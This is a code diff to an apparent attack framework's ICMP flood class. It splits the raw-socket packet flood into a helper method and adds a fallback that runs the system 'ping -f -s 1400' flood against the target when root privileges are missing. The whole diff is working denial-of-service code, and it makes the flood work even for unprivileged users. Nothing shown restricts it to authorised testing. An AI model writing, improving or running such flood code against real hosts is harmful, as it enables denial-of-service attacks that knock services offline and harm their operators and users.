@@ -55,38 +55,110 @@ class ICMPFloodAttack(BaseAttack):
             packet_count = self.params.get('packet_count', 10000)
             packet_rate = self.params.get('packet_rate', 1000)
             payload_size = self.params.get('payload_size', 56)
-            
+
             # Calculate delay between packets
             delay = 1.0 / packet_rate if packet_rate > 0 else 0.001
-            
-            # Create raw socket
-            sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
-            sock.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
-            
+
+            # Try raw socket first, fallback to system ping if not available
+            attack_successful = False
+
+            # Method 1: Raw socket (requires root)
             try:
-                # Create and send packets
-                for i in range(packet_count):
-                    if not self.is_running:
-                        break
-                    
-                    # Create ICMP packet
-                    packet = self._create_icmp_packet(payload_size)
-                    
-                    # Send packet
-                    sock.sendto(packet, (self.target['host'], 0))
-                    
-                    # Update statistics
-                    self._update_stats(packets=1, bytes=len(packet))
-                    
-                    # Add delay
-                    if delay > 0:
-                        time.sleep(delay)
-                        
-            finally:
-                sock.close()
-                
+                sock = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+                sock.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
+                print("🚀 Using raw socket for ICMP flood")
+
+                try:
+                    attack_successful = self._send_raw_packets(sock, packet_count, delay, payload_size)
+                finally:
+                    sock.close()
+
+            except PermissionError:
+                print("⚠️ Raw socket requires root privileges, trying alternative method...")
+                # Method 2: System ping command (fallback)
+                attack_successful = self._send_system_ping(packet_count, packet_rate)
+
+            if not attack_successful:
+                self._add_error("ICMP flood attack failed - no suitable method available")
+
         except Exception as e:
             self._add_error(f"ICMP flood execution error: {str(e)}")
+
+    def _send_raw_packets(self, sock, packet_count: int, delay: float, payload_size: int) -> bool:
+        """Send packets using raw socket"""
+        try:
+            for i in range(packet_count):
+                if not self.is_running:
+                    break
+
+                try:
+                    # Create ICMP packet
+                    packet = self._create_icmp_packet(payload_size)
+
+                    # Send packet
+                    sock.sendto(packet, (self.target['host'], 0))
+
+                    # Update statistics - packets sent successfully
+                    self._update_stats(packets=1, bytes=len(packet), requests=1, successful_requests=1)
+
+                except socket.error as e:
+                    # Packet send failed
+                    self._add_error(f"Packet send error: {str(e)}")
+                    self._update_stats(packets=1, bytes=0, requests=1, successful_requests=0)
+
+                # Add delay between packets
+                if delay > 0:
+                    time.sleep(delay)
+
+                # Periodic progress update
+                if i % 100 == 0 and i > 0:
+                    print(f"🚀 ICMP Flood: Sent {i}/{packet_count} packets")
+
+            return True
+
+        except Exception as e:
+            self._add_error(f"Raw packet sending error: {str(e)}")
+            return False
+
+    def _send_system_ping(self, packet_count: int, packet_rate: int) -> bool:
+        """Send packets using system ping command (fallback)"""
+        try:
+            import subprocess
+
+            # Calculate duration based on packet count and rate
+            duration = max(1, packet_count // packet_rate)
+
+            print(f"🚀 Using system ping for {duration} seconds")
+
+            # Use ping command with flood option
+            cmd = ['ping', '-f', '-s', '1400', self.target['host']]
+
+            try:
+                process = subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+
+                # Let it run for the calculated duration
+                time.sleep(duration)
+
+                # Try to terminate gracefully
+                process.terminate()
+                try:
+                    process.wait(timeout=2)
+                except subprocess.TimeoutExpired:
+                    process.kill()
+
+                # Estimate packets sent based on duration and rate
+                estimated_packets = min(packet_count, duration * packet_rate)
+                self._update_stats(packets=estimated_packets, bytes=estimated_packets * 1448, requests=estimated_packets, successful_requests=estimated_packets)
+
+                return True
+
+            except FileNotFoundError:
+                self._add_error("System ping command not found")
+                return False
+
+        except Exception as e:
+            self._add_error(f"System ping error: {str(e)}")
+            return False
     
     def _create_icmp_packet(self, payload_size: int) -> bytes:
         """Create ICMP echo request packet"""
@@ -160,5 +232,6 @@ class ICMPFloodAttack(BaseAttack):
             local_ip = s.getsockname()[0]
             s.close()
             return local_ip
-        except:
+        except Exception as e:
+            print(f"Warning: Could not determine local IP: {e}")
             return "127.0.0.1"
